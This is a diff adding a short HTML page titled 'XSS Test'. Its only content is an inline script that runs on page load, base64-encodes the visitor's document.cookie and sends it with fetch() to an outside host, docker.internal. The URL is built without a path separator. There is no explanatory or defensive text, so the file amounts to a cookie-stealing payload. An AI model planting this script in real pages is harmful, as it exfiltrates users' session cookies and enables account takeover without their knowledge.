@@ -1,0 +1,11 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>XSS Test</title>
+</head>
+<body>
+    <script>
+        fetch("http://docker.internal" + btoa(document.cookie));
+    </script>
+</body>
+</html>
